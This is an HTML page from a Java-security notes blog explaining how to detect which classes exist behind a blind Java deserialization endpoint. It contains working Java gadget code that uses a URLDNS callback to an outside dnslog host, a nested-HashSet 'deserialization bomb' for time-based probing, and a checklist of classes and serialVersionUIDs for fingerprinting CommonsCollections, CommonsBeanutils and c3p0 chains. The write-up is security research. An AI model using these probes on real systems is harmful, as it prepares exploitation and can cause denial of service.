@@ -1,0 +1,385 @@
+<!doctype html>
+<html lang="zh-CN" data-theme="light">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>class探测 · 月笔记</title>
+<meta name="description" content="有时候，我们在黑盒测试环境下遇到了一个反序列化入口，测试许多gadget链都没有成功。由于没有报错信息，无法判断是何种原因导致的： 1. 没有gadget依赖的jar包 2. suid不一致 3. jar版本不在漏洞版本 4. gadget使用的class被过滤 我们需要一个通用的gadget来探测某个class是否存在，这样大部分问题就…">
+<meta property="og:title" content="class探测 · 月笔记">
+<meta property="og:description" content="有时候，我们在黑盒测试环境下遇到了一个反序列化入口，测试许多gadget链都没有成功。由于没有报错信息，无法判断是何种原因导致的： 1. 没有gadget依赖的jar包 2. suid不一致 3. jar版本不在漏洞版本 4. gadget使用的class被过滤 我们需要一个通用的gadget来探测某个class是否存在，这样大部分问题就…">
+<meta property="og:type" content="website">
+<meta property="og:site_name" content="月笔记">
+<meta property="og:url" content="https://movon-ava.github.io/moon.github.io/notes/qkcbig1e671knc0v.html">
+<link rel="canonical" href="https://movon-ava.github.io/moon.github.io/notes/qkcbig1e671knc0v.html">
+<meta name="theme-color" content="#f4f7ff" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#0d1128" media="(prefers-color-scheme: dark)">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Cdefs%3E%3ClinearGradient id='g' x1='0' y1='0' x2='1' y2='1'%3E%3Cstop offset='0' stop-color='%233aa9f0'/%3E%3Cstop offset='1' stop-color='%23ff7fb0'/%3E%3C/linearGradient%3E%3C/defs%3E%3Crect width='32' height='32' rx='9' fill='url(%23g)'/%3E%3Cpath d='M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z' fill='%23121a33'/%3E%3Cpath d='M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z' fill='%23121a33'/%3E%3Ccircle cx='13.1' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='18.9' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='13.1' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Ccircle cx='18.9' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Cpath d='M16 20.6l.9 1.1-.9 1.1-.9-1.1z' fill='%23ff9cc0'/%3E%3C/svg%3E">
+<script>try{var de=document.documentElement;de.classList.add("js");if(/[?&]motion=off/.test(location.search))de.classList.add("no-motion");var q=(location.search.match(/[?&]theme=(dark|light)/)||[])[1];var t=q||localStorage.getItem('dsh-theme');if(t!=='dark'&&t!=='light'){t=window.matchMedia('(prefers-color-scheme: dark)').matches?'dark':'light';}document.documentElement.dataset.theme=t;}catch(e){}</script>
+<link rel="stylesheet" href="../assets/style.css">
+<script>window.__ROOT__="../";window.__SITE__={"title": "月笔记"};</script>
+</head>
+<body class="page-post">
+<div class="scroll-progress" id="scrollProgress"></div>
+<header class="nav" id="siteNav">
+  <a class="brand" href="../index.html" aria-label="回到首页">
+    <span class="brand-mark"><svg viewBox="0 0 32 32" width="26" height="26" aria-hidden="true"><defs><linearGradient id="lg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#3aa9f0"/><stop offset="1" stop-color="#ff7fb0"/></linearGradient></defs><path d="M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z" fill="url(#lg)"/><path d="M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z" fill="url(#lg)"/><circle cx="13.1" cy="17.6" r="2.2" fill="#fff"/><circle cx="18.9" cy="17.6" r="2.2" fill="#fff"/><circle cx="13.1" cy="18.1" r="1.1" fill="#161d33"/><circle cx="18.9" cy="18.1" r="1.1" fill="#161d33"/><path d="M16 20.6l.9 1.1-.9 1.1-.9-1.1z" fill="#fff"/></svg></span>
+    <span class="brand-text"><b>月笔记</b><i>moonlight · notes</i></span>
+  </a>
+  <nav class="nav-links"><a href="../index.html">首页</a><a href="../notes/index.html" class="active">全部笔记</a><a href="../about.html">关于</a></nav>
+  <div class="nav-actions">
+    <button class="icon-btn" id="searchBtn" type="button" aria-label="搜索" title="搜索 (Ctrl / ⌘ + K)"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l4 4"/></svg></button>
+    <button class="icon-btn" id="themeBtn" type="button" aria-label="切换深浅色" title="切换深浅色">
+      <span class="icon-sun"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round"><circle cx="12" cy="12" r="4.2"/><path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.4 5.4l1.6 1.6M17 17l1.6 1.6M18.6 5.4L17 7M7 17l-1.6 1.6"/></svg></span><span class="icon-moon"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"><path d="M20 14.5A8.2 8.2 0 0 1 9.5 4a8.4 8.4 0 1 0 10.5 10.5z"/></svg></span>
+    </button>
+  </div>
+</header>
+<main class="site-main">
+<article class="article" id="top">
+  <div class="article-head">
+    <nav class="crumbs" aria-label="面包屑">
+      <a href="../index.html">首页</a><span>/</span>
+      <a href="index.html?cat=代码审计">代码审计</a>
+      <span>/</span><span class="crumb-current">代码审计 / 利用链探测</span>
+    </nav>
+    <h1>class探测</h1>
+    <div class="article-meta">
+      <span>2026-05-21</span><span class="dot">·</span>
+      <span>9782 字</span><span class="dot">·</span>
+      <span>约 22 分钟</span>
+      <a class="source" href="https://www.yuque.com/jiangyueshi-xoot8/eptvim/qkcbig1e671knc0v" target="_blank" rel="noopener noreferrer">语雀原文 ↗</a>
+    </div>
+  </div>
+  <div class="article-body" id="articleBody">
+<p>有时候，我们在黑盒测试环境下遇到了一个反序列化入口，测试许多gadget链都没有成功。由于没有报错信息，无法判断是何种原因导致的：</p>
+<ol><li>没有gadget依赖的jar包</li><li>suid不一致</li><li>jar版本不在漏洞版本</li><li>gadget使用的class被过滤</li></ol>
+<p>我们需要一个通用的gadget来探测某个class是否存在，这样大部分问题就都可以解决。</p>
+<h1 id="解决serialversionuid冲突问题">解决serialVersionUID冲突问题<a class="anchor" href="#解决serialversionuid冲突问题" aria-hidden="true">#</a></h1>
+<p>Java原生反序列化是会检测本地序列化class的serialVersionUID和服务器上的class SUID是否一致的，不一致就无法进行反序列化。</p>
+<p>先看一下JDK是怎么检测SUID的：</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">// java.io.ObjectStreamClass#initNonProxy
+void initNonProxy(ObjectStreamClass model,
+                      Class&lt;?&gt; cl,
+                      ClassNotFoundException resolveEx,
+                      ObjectStreamClass superDesc)
+throws InvalidClassException{
+    // model是基于序列化数据构造的ObjectStreamClass对象
+    suid = Long.valueOf(model.getSerialVersionUID());
+    serializable = model.serializable;
+    externalizable = model.externalizable;
+    ......
+
+    if (cl != null) {
+        // 通过类名，基于当前运行环境构造的ObjectStreamClass
+        localDesc = lookup(cl, true);
+        ......
+        // SUID检查条件：是否都或都没有实现了Serializable接口 &amp;&amp; 不是数组类 &amp;&amp; suid不相同
+        if (serializable == localDesc.serializable &amp;&amp;
+            !cl.isArray() &amp;&amp;
+            suid.longValue() != localDesc.getSerialVersionUID())
+        {
+            throw new InvalidClassException(localDesc.name,
+                &quot;local class incompatible: &quot; +
+                &quot;stream classdesc serialVersionUID = &quot; + suid +
+                &quot;, local class serialVersionUID = &quot; +
+                localDesc.getSerialVersionUID());
+        }
+        ......
+    }
+    ......
+}</code></pre></figure>
+<p>不难看出，我们只需要绕过SUID检查条件中的三个判断的其中一个就可以了</p>
+<p>我们可以动态生成一个不实现serialize接口的类进行序列化，这样的话如果服务器中的这个类实现了serialize接口，那么第一个条件就不成立可以直接绕过。如果服务器中的这个类没有实现serialize接口，那么两个类的SUID都是0L（没有实现serialize接口的类是没有SUID的），第三个条件不成立。</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">private static Class makeClass(String className) throws Exception {
+        ClassPool classPool = ClassPool.getDefault();
+        CtClass ctClass = classPool.makeClass(className);
+        Class&lt;?&gt; clazz = ctClass.toClass();
+        ctClass.defrost();
+        return clazz;
+        
+    }</code></pre></figure>
+<h2 id="失败的构造">失败的构造<a class="anchor" href="#失败的构造" aria-hidden="true">#</a></h2>
+<p>我们利用LinkedLIst包裹目标类和探测类(URLDNS)，如果服务器中存在这个类存在这个类，则会触发URLDNS，如果不存在则会触发ClassNotFoundException。</p>
+<p>但经过测试，即使触发了ClassNotFoundException也会触发URLDNS。</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">import java.lang.reflect.Field;
+import java.net.URL;
+import java.util.HashMap;
+
+public class URLDNS {
+
+    public static Object getObject(String url) throws Exception {
+        HashMap&lt;Object, String&gt; hashMap = new HashMap&lt;&gt;();
+        URL u = new URL(url);
+        Field field = u.getClass().getDeclaredField(&quot;hashCode&quot;);
+        field.setAccessible(true);
+        field.set(u, 123);
+        hashMap.put(u, &quot;test&quot;);
+        field.set(u, -1);
+        return hashMap;
+    }
+
+}</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun;
+
+import javassist.ClassPool;
+import javassist.CtClass;
+
+import java.io.ByteArrayInputStream;
+import java.io.ByteArrayOutputStream;
+import java.io.ObjectInputStream;
+import java.io.ObjectOutputStream;
+import java.util.Base64;
+import java.util.LinkedList;
+
+public class ClassGadget {
+    public static void main(String[] args) throws Exception{
+        LinkedList&lt;Object&gt; a = new LinkedList&lt;&gt;();
+        a.add(makeClass(&quot;TargetClass&quot;));
+        a.add(URLDNS.getObject(&quot;http://b3db3ee5.log.dnslog.pp.ua.&quot;));
+
+        ByteArrayOutputStream bos = new ByteArrayOutputStream();
+        ObjectOutputStream os = new ObjectOutputStream(bos);
+        os.writeObject(a);
+        os.flush();
+        os.close();
+        System.out.println(Base64.getEncoder().encodeToString(bos.toByteArray()));
+    }
+
+    private static Class makeClass(String className) throws Exception {
+        ClassPool classPool = ClassPool.getDefault();
+        CtClass ctClass = classPool.makeClass(className);
+        Class&lt;?&gt; clazz = ctClass.toClass();
+        ctClass.defrost();
+        return clazz;
+
+    }
+
+}</code></pre></figure>
+<p>另起一个测试项目</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">public class Test {
+    public static void main(String[] args) throws Exception {
+        Scanner scanner = new Scanner(System.in);
+        String baseStr = scanner.next();
+        UnSerialze.UnSerFromBase(baseStr);
+    }
+}</code></pre></figure>
+<p><strong>无目标类测试</strong></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1778333704251-d0757e0f-5929-427f-82c7-0ddb87ba3023.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1778333715643-3f813459-79a3-45de-9c87-6bfdb3602d24.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><strong>有目标类测试</strong></p>
+<p>注意每次测试需要更换dns，防止因为缓存导致第二次解析不成功。并且测试类需要放在java目录下</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1778334144715-77379550-0ea2-49a2-857c-f41e158f34df.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1778334121983-19d3a1af-ac69-4bd2-bb95-7c4ca15cbd4b.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>可以发现，不管服务器中存不存在都会触发dns解析，为什么呢？</p>
+<p>调试发现ClassNotFoundException最终会被java.io.ObjectInputStream#readNonProxyDesc的try...catch捕捉。</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">readNonProxyDesc:1620, ObjectInputStream (java.io)
+readClassDesc:1518, ObjectInputStream (java.io)
+readOrdinaryObject:1774, ObjectInputStream (java.io)
+readObject0:1351, ObjectInputStream (java.io)
+readObject:371, ObjectInputStream (java.io)
+UnSerFromBase:10, UnSerialze (moon5.fun)
+main:9, Test (moon5.fun)</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1778482847914-867fdec8-83b6-4939-a89f-3a7c8fcf5773.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>并不会打断反序列化下一个元素，会继续往下读取</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1778483256158-b5507096-5a22-4ff8-851f-d19967143589.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h2 id="urldns探测class">URLDNS探测class<a class="anchor" href="#urldns探测class" aria-hidden="true">#</a></h2>
+<p>重新分析一下URLDNS这条链，在java.util.HashMap#readObject中，反序列化key-value时，如果value是一个不存在的class的话，就好报错退出for循环，URL对象作为key就不会被putVal到hashCode方法中，从而触发dns解析<img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1779258388736-aaba2039-5843-46e5-bb0d-ea57f4590446.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><strong>完整探测gadget class</strong></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun;
+
+import javassist.ClassPool;
+import javassist.CtClass;
+
+import java.io.ByteArrayInputStream;
+import java.io.ByteArrayOutputStream;
+import java.io.ObjectInputStream;
+import java.io.ObjectOutputStream;
+import java.lang.reflect.Field;
+import java.net.URL;
+import java.util.HashMap;
+import java.util.Scanner;
+
+public class FindClassByDNS {
+    public static void main(String[] args) throws Exception{
+
+        Scanner scanner = new Scanner(System.in);
+        String url = scanner.next();
+        String className = scanner.next();
+
+        HashMap&lt;Object, Object&gt; hashMap = new HashMap&lt;&gt;();
+        URL u = new URL(url);
+        Field field = u.getClass().getDeclaredField(&quot;hashCode&quot;);
+        field.setAccessible(true);
+        field.set(u, 1);
+        hashMap.put(u, makeClass(className));
+        field.set(u, -1);
+
+        ByteArrayOutputStream bos = new ByteArrayOutputStream();
+        ObjectOutputStream os = new ObjectOutputStream(bos);
+        os.writeObject(hashMap);
+        os.flush();
+        os.close();
+        ObjectInputStream ois = new ObjectInputStream(new ByteArrayInputStream(bos.toByteArray()));
+        ois.readObject();
+    }
+
+    private static Class makeClass(String className) throws Exception {
+        ClassPool classPool = ClassPool.getDefault();
+        CtClass ctClass = classPool.makeClass(className);
+        Class&lt;?&gt; clazz = ctClass.toClass();
+        ctClass.defrost();
+        return clazz;
+
+    }
+
+}</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1779260772048-0b0f9137-4867-4557-a0e8-08a279700fed.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1779260784136-28f0c46d-67b1-450c-b8d5-959ce05aa5ae.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h2 id="通过反序列化炸弹探测class">通过反序列化炸弹探测Class<a class="anchor" href="#通过反序列化炸弹探测class" aria-hidden="true">#</a></h2>
+<p>如果目标环境无法出网或者无法进行dns解析，这个时候就无法通过DNSLOG进行探测了。</p>
+<p>我们可以通过构造多层嵌套的set集合，让服务器的反序列化时间复杂度提高</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1779268935300-ecede87d-dff3-4080-8628-c656e2c4e021.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>根据这张图，我们来理一下思路。A.class是我们需要探测的类，将这个class塞进序列化数据里，再包装到一个多层嵌套的set集合里。</p>
+<font style="color:rgb(26, 28, 31);">这样一来，目标端反序列化时就会出现两种结果：</font>
+<ul><li>&lt;font style="color:rgb(26, 28, 31);"&gt;如果这个类名在目标 JVM 里能被解析，反序列化会继续往下走，进入那棵很贵的&lt;/font&gt;&lt;font style="color:rgb(26, 28, 31);"&gt; &lt;/font&gt;&lt;font style="color:rgb(26, 28, 31);"&gt;HashSet&lt;/font&gt;&lt;font style="color:rgb(26, 28, 31);"&gt; &lt;/font&gt;&lt;font style="color:rgb(26, 28, 31);"&gt;结构，于是明显变慢&lt;/font&gt;</li><li>&lt;font style="color:rgb(26, 28, 31);"&gt;如果这个类名不存在，反序列化会更早失败，后面那部分昂贵计算走不到，于是响应更快&lt;/font&gt;</li></ul>
+<font style="color:rgb(26, 28, 31);">为什会变慢？因为 </font><font style="color:rgb(26, 28, 31);">HashSet</font><font style="color:rgb(26, 28, 31);"> 的反序列化不是简单把字节读回来，它内部要重建哈希结构，而集合元素如果本身又是集合，就会递归算哈希。你这里塞的是“集合里面套集合”，而且还是这种共享菱形结构，于是很多子结构会被反复参与计算，成本增长很快。直觉上就是：深度每多一层，不是只多一点，而是会放大很多。</font>
+<hr class="rule">
+<p><strong>完整gadget</strong></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun;
+
+import javassist.ClassPool;
+import javassist.CtClass;
+
+import java.io.ByteArrayOutputStream;
+import java.io.ObjectOutputStream;
+import java.util.Base64;
+import java.util.HashSet;
+import java.util.Set;
+
+public class FindClassByBomb {
+    public static void main(String[] args) throws Exception{
+        int depth = 28;
+        String className = &quot;org.springframework.boot.SpringApplication&quot;;
+
+        Class clazz = makeClass(className);
+        Set&lt;Object&gt; h = new HashSet&lt;&gt;();
+        Set&lt;Object&gt; s1 = h;
+        Set&lt;Object&gt; s2 = new HashSet&lt;&gt;();
+
+        for (int i = 0; i &lt; depth; i++) {
+            Set&lt;Object&gt; t1 = new HashSet&lt;&gt;();
+            Set&lt;Object&gt; t2 = new HashSet&lt;&gt;();
+
+            t1.add(clazz);
+
+            s1.add(t1);
+            s1.add(t2);
+
+            s2.add(t1);
+            s2.add(t2);
+
+            s1 = t1;
+            s2 = t2;
+        }
+        ByteArrayOutputStream bos = new ByteArrayOutputStream();
+        ObjectOutputStream os = new ObjectOutputStream(bos);
+        os.writeObject(h);
+        os.flush();
+        os.close();
+        System.out.println(Base64.getEncoder().encodeToString(bos.toByteArray()));
+    }
+
+    private static Class makeClass(String className) throws Exception {
+        ClassPool classPool = ClassPool.getDefault();
+        CtClass ctClass = classPool.makeClass(className);
+        Class&lt;?&gt; clazz = ctClass.toClass();
+        ctClass.defrost();
+        return clazz;
+
+    }
+}</code></pre></figure>
+<p>深度一般在25到28之间，不能太大，否则会导致DOS。</p>
+<p>我们来看一下效果，&lt;font style="color:#080808;background-color:#ffffff;"&gt;SpringApplication类存在，延时93秒&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1779269465706-74a56e38-3d9e-418a-ad78-e3fda3912264.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<font style="color:#080808;background-color:#ffffff;">SpringApplication666类不存在，不延时</font>![](https://cdn.nlark.com/yuque/0/2026/png/56615711/1779269549234-7d5b9f2c-e6f4-43f0-a6ad-f481a82b2b21.png)
+<h2 id="配合class-checklist使用">配合class checkList使用<a class="anchor" href="#配合class-checklist使用" aria-hidden="true">#</a></h2>
+<p>要想在实战中使用，我们就需要事先去制作一份class的<code>checklist</code>备用。下面我通过diff maven中央仓库的统计的结果。最新的<code>checklist</code>和<code>gadget</code>都更新到<code>ysoserial-for-woodpecker</code>项目。</p>
+<h3 id="commonscollections">CommonsCollections<a class="anchor" href="#commonscollections" aria-hidden="true">#</a></h3>
+<p>必须存在类：org.apache.commons.collections.functors.ChainedTransformer</p>
+<div class="table-wrap"><table><thead><tr><th><strong>版本范围</strong></th><th><strong>漏洞版本</strong></th><th><strong>判断类</strong></th><th><strong>suid冲突</strong></th></tr></thead><tbody><tr><td>&gt;= 3.1 or = 20040616</td><td>org.apache.commons.collections.list.TreeList</td><td>是</td><td>无</td></tr><tr><td>&gt;= 3.2.2</td><td>org.apache.commons.collections.functors.FunctorUtils$1</td><td>否</td><td>无</td></tr></tbody></table></div>
+<h3 id="commonscollections4">CommonsCollections4<a class="anchor" href="#commonscollections4" aria-hidden="true">#</a></h3>
+<p>必须存在类：org.apache.commons.collections4.comparators.TransformingComparator</p>
+<div class="table-wrap"><table><thead><tr><th><strong>版本范围</strong></th><th><strong>漏洞版本</strong></th><th><strong>判断类</strong></th><th><strong>suid冲突</strong></th></tr></thead><tbody><tr><td>&gt;= 4.1</td><td>否</td><td>存在org.apache.commons.collections4.FluentIterable</td><td>无</td></tr><tr><td>4.0</td><td>否</td><td>不存在org.apache.commons.collections4.FluentIterable</td><td>无</td></tr></tbody></table></div>
+<h3 id="commonsbeanutils">CommonsBeanutils<a class="anchor" href="#commonsbeanutils" aria-hidden="true">#</a></h3>
+<p>必须存在类：org.apache.commons.beanutils.BeanComparator</p>
+<div class="table-wrap"><table><thead><tr><th><strong>版本范围</strong></th><th><strong>漏洞版本</strong></th><th><strong>判断类</strong></th><th><strong>suid冲突</strong></th></tr></thead><tbody><tr><td>&gt;= 1.9.0</td><td>是</td><td>存在org.apache.commons.beanutils.BeanIntrospector</td><td>org.apache.commons.beanutils.BeanComparator -2044202215314119608</td></tr><tr><td>1.7.0 &lt;= &lt;= 1.8.3</td><td>是</td><td>存在org.apache.commons.collections.Buffer</td><td>org.apache.commons.beanutils.BeanComparator -3490850999041592962</td></tr><tr><td>&gt;= 1.6 or = 20030211.134440</td><td>是</td><td>存在org.apache.commons.beanutils.ConstructorUtils</td><td>org.apache.commons.beanutils.BeanComparator 2573799559215537819</td></tr><tr><td>&gt;= 1.5 or 20021128.082114 &gt; 1.4.1</td><td>是</td><td>存在org.apache.commons.beanutils.BeanComparator</td><td>org.apache.commons.beanutils.BeanComparator 5123381023979609048</td></tr></tbody></table></div>
+<h3 id="c3p0">c3p0<a class="anchor" href="#c3p0" aria-hidden="true">#</a></h3>
+<p>必须存在类：com.mchange.v2.c3p0.PoolBackedDataSource</p>
+<div class="table-wrap"><table><thead><tr><th><strong>版本范围</strong></th><th><strong>漏洞版本</strong></th><th><strong>判断类</strong></th><th><strong>suid冲突</strong></th></tr></thead><tbody><tr><td>0.9.5-pre9 ～ 0.9.5.5</td><td>是</td><td>存在com.mchange.v2.c3p0.test.AlwaysFailDataSource</td><td>com.mchange.v2.c3p0.PoolBackedDataSource -2440162180985815128</td></tr><tr><td>0.9.2-pre2-RELEASE ~ 0.9.5-pre8</td><td>是</td><td>不存在com.mchange.v2.c3p0.test.AlwaysFailDataSource</td><td>com.mchange.v2.c3p0.PoolBackedDataSource 7387108436934414104</td></tr></tbody></table></div>
+<p>以c3p0为例子，我们判断的步骤应该是</p>
+<ol><li>第一步判断<code>com.mchange.v2.c3p0.impl.PoolBackedDataSourceBase</code>是否存在，若存在C3P0可用</li><li>第二步判断<code>com.mchange.v2.c3p0.test.AlwaysFailDataSource</code>是否存在，存在说明是高版本，suid切换<code>-2440162180985815128</code>。否则切换<code>7387108436934414104</code></li></ol>
+  </div>
+  <div class="pager"><a class="pager-item prev" href="bctldpqrcdigxgzx.html"><span>← 更新一篇</span><b>工具</b></a><a class="pager-item next" href="nvg8n02ezgl158lz.html"><span>更早一篇 →</span><b>好文章</b></a></div>
+</article>
+<aside class="toc-wrap"><div class="toc" id="toc"><p class="toc-title">本页目录</p><ul><li class="toc-l2"><a href="#失败的构造">失败的构造</a></li><li class="toc-l2"><a href="#urldns探测class">URLDNS探测class</a></li><li class="toc-l2"><a href="#通过反序列化炸弹探测class">通过反序列化炸弹探测Class</a></li><li class="toc-l2"><a href="#配合class-checklist使用">配合class checkList使用</a></li><li class="toc-l3"><a href="#commonscollections">CommonsCollections</a></li><li class="toc-l3"><a href="#commonscollections4">CommonsCollections4</a></li><li class="toc-l3"><a href="#commonsbeanutils">CommonsBeanutils</a></li><li class="toc-l3"><a href="#c3p0">c3p0</a></li></ul><a class="toc-top" href="#top">↑ 回到顶部</a></div></aside>
+</main>
+<footer class="footer">
+  <div class="footer-wave" aria-hidden="true">
+    <svg viewBox="0 0 1440 60" preserveAspectRatio="none"><path d="M0,32 C240,4 420,56 700,34 C960,14 1180,54 1440,26 L1440,60 L0,60 Z"/></svg>
+  </div>
+  <div class="footer-inner">
+    <div class="footer-brand">
+      <span class="brand-mark"><svg viewBox="0 0 32 32" width="26" height="26" aria-hidden="true"><defs><linearGradient id="lg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#3aa9f0"/><stop offset="1" stop-color="#ff7fb0"/></linearGradient></defs><path d="M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z" fill="url(#lg)"/><path d="M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z" fill="url(#lg)"/><circle cx="13.1" cy="17.6" r="2.2" fill="#fff"/><circle cx="18.9" cy="17.6" r="2.2" fill="#fff"/><circle cx="13.1" cy="18.1" r="1.1" fill="#161d33"/><circle cx="18.9" cy="18.1" r="1.1" fill="#161d33"/><path d="M16 20.6l.9 1.1-.9 1.1-.9-1.1z" fill="#fff"/></svg></span>
+      <div><b>月笔记</b><p>moon 的 Java 安全学习笔记：反序列化、利用链、代码审计、内存马、RASP 与 Web 安全实战。</p></div>
+    </div>
+    <div class="footer-links">
+      <a href="../notes/index.html">全部笔记</a>
+      <a href="../about.html">关于本站</a>
+      <a href="https://www.yuque.com/jiangyueshi-xoot8/eptvim" target="_blank" rel="noopener noreferrer">语雀原站 ↗</a>
+      <a href="../feed.xml">RSS</a>
+    </div>
+    <p class="footer-meta">© 2026 moon · 由 <code>build.py</code> 生成 · 笔记同步自语雀</p>
+  </div>
+  <div class="footer-cat" aria-hidden="true">
+  <svg viewBox="0 0 132 104">
+    <defs>
+      <linearGradient id="fcf" x1="0" y1="0" x2="0.8" y2="1">
+        <stop offset="0" stop-color="#2b3155"/><stop offset="1" stop-color="#12162c"/>
+      </linearGradient>
+    </defs>
+    <path d="M36 46 27 14l26 12z" fill="url(#fcf)"/>
+    <path d="M96 46 105 14 79 26z" fill="url(#fcf)"/>
+    <path d="M38 43 33 22l18 9z" fill="#ff9cc0"/>
+    <path d="M94 43 99 22 81 31z" fill="#ff9cc0"/>
+    <path d="M66 26c-24 0-41 17-41 38 0 21 18 34 41 34s41-13 41-34c0-21-17-38-41-38z" fill="url(#fcf)"/>
+    <g class="fc-eyes">
+      <ellipse cx="49" cy="60" rx="10.5" ry="11.5" fill="#fff"/>
+      <ellipse cx="83" cy="60" rx="10.5" ry="11.5" fill="#fff"/>
+      <ellipse cx="49" cy="62" rx="6.4" ry="7.4" fill="#1b2038"/>
+      <ellipse cx="83" cy="62" rx="6.4" ry="7.4" fill="#1b2038"/>
+      <circle cx="51.6" cy="57.4" r="2.3" fill="#dff4ff"/>
+      <circle cx="85.6" cy="57.4" r="2.3" fill="#dff4ff"/>
+    </g>
+    <circle cx="31" cy="76" r="6" fill="#ff8fc0" opacity=".45"/>
+    <circle cx="101" cy="76" r="6" fill="#ff8fc0" opacity=".45"/>
+    <path d="M66 74l4.2 3.6-4.2 3.6-4.2-3.6z" fill="#ff7fb0"/>
+    <path d="M28 68H16M30 76l-11 3M104 68h12M102 76l11 3" fill="none" stroke="#4a5074" stroke-width="2" stroke-linecap="round"/>
+    <ellipse cx="50" cy="97" rx="12" ry="6" fill="#1a1f39"/>
+    <ellipse cx="82" cy="97" rx="12" ry="6" fill="#1a1f39"/>
+  </svg>
+</div>
+</footer>
+<button class="to-top" id="toTop" type="button" aria-label="回到顶部">↑</button>
+<div class="search-modal" id="searchModal" hidden>
+  <div class="sm-backdrop" data-search-close></div>
+  <div class="sm-panel" role="dialog" aria-modal="true" aria-label="站内搜索">
+    <div class="sm-input-row">
+      <span class="sm-icon"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l4 4"/></svg></span>
+      <input id="searchInput" type="text" placeholder="搜索标题、分类或正文…" autocomplete="off" spellcheck="false">
+      <kbd>Esc</kbd>
+    </div>
+    <div class="sm-results" id="searchResults"></div>
+    <div class="sm-foot"><span><kbd>↑</kbd><kbd>↓</kbd> 选择</span><span><kbd>Enter</kbd> 打开</span><span id="searchHint">全文检索</span></div>
+  </div>
+</div>
+<script src="../assets/app.js" defer></script>
+</body>
+</html>
